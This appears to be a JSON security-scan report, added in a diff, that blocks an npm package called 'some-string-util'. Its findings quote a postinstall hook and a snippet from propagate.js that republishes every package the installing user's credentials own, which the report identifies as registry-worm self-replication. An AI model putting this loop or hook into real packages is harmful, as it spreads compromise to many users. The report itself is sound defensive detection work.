@@ -1,0 +1,150 @@
+{
+  "schemaVersion": 1,
+  "verdict": "block",
+  "grade": "F",
+  "score": 59,
+  "parameters": {
+    "installHooks": {
+      "score": 65,
+      "grade": "D",
+      "weight": 0.1,
+      "weightedScore": 6.5,
+      "findingCount": 1
+    },
+    "codeExecution": {
+      "score": 95,
+      "grade": "A",
+      "weight": 0.15,
+      "weightedScore": 14.25,
+      "findingCount": 1
+    },
+    "dataAccess": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "networkExposure": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "persistence": {
+      "score": 30,
+      "grade": "F",
+      "weight": 0.1,
+      "weightedScore": 3,
+      "findingCount": 1
+    },
+    "obfuscation": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "knownVulnerabilities": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "provenance": {
+      "score": 90,
+      "grade": "A-",
+      "weight": 0.1,
+      "weightedScore": 9,
+      "findingCount": 2
+    },
+    "injectionResistance": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "evidenceCompleteness": {
+      "score": 90,
+      "grade": "A-",
+      "weight": 0.05,
+      "weightedScore": 4.5,
+      "findingCount": 2
+    }
+  },
+  "summary": "Block installation: 1 high-severity finding(s) require rejection or deep manual investigation.",
+  "packageName": "some-string-util",
+  "riskBands": [
+    {
+      "band": "registry-self-publish",
+      "label": "registry-self-publish",
+      "severity": "high",
+      "count": 1,
+      "examples": [
+        "propagate.js"
+      ],
+      "rationale": "Publishes to the package registry from install-time code, or enumerates which packages the current credentials can reach before publishing — the self-replication step that turns one compromised account into hundreds of compromised packages."
+    },
+    {
+      "band": "lifecycle-script",
+      "label": "lifecycle-script",
+      "severity": "medium",
+      "count": 1,
+      "examples": [
+        "package.json"
+      ],
+      "rationale": "Runs a script at install time with the installing user's privileges."
+    },
+    {
+      "band": "missing-metadata",
+      "label": "missing-metadata",
+      "severity": "info",
+      "count": 2,
+      "examples": [
+        "NPM_METADATA",
+        "GITHUB_METADATA"
+      ],
+      "rationale": "Provenance metadata (npm registry / GitHub) absent or weak; cross-checks skipped."
+    }
+  ],
+  "findings": [
+    {
+      "severity": "high",
+      "category": "registry-self-publish",
+      "file": "propagate.js",
+      "snippet": "list packages --json').toString()); for(const name of Object.keys(owned)){ cp.execSync('npm publish --access public',{cwd:'/tmp/staged/'+name}); }",
+      "rationale": "Publishes to the package registry from code that runs at install time. An install hook that republishes is the self-replication step of a registry worm — this is how one compromised account became hundreds of compromised packages in the Shai-Hulud campaigns."
+    },
+    {
+      "severity": "medium",
+      "category": "install-hook",
+      "file": "package.json",
+      "snippet": "\"postinstall\": \"node propagate.js\"",
+      "rationale": "Install-time scripts run automatically with the installing user's privileges and require manual review."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "GITHUB_METADATA",
+      "snippet": "GITHUB_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "NPM_METADATA",
+      "snippet": "NPM_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "code-execution",
+      "file": "propagate.js",
+      "snippet": "require('child_process')",
+      "rationale": "Uses child_process / shell execution. Common in build tools and CLIs."
+    }
+  ]
+}
